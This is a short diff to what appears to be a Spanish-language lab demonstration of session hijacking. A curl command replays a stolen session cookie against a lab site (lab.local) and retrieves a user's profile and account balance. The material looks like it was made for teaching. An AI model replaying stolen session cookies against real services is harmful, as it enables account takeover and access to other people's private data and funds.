@@ -1,4 +1,4 @@
-# El atacante consiguió:  sid=2c1887382b908b753f2ff5420e0efda4
-$ curl -H "Cookie: sid=<robada>" https://lab.local/perfil
+# El atacante consiguió:  sid=31a5ac79c5dfae4a83687da233ef4f6c
+$ curl -s --cacert ca.crt -H 'Cookie: sid=31a5ac79c5dfae4a83687da233ef4f6c' https://lab.local/perfil
 Perfil de ana
 Saldo: $12,480.00
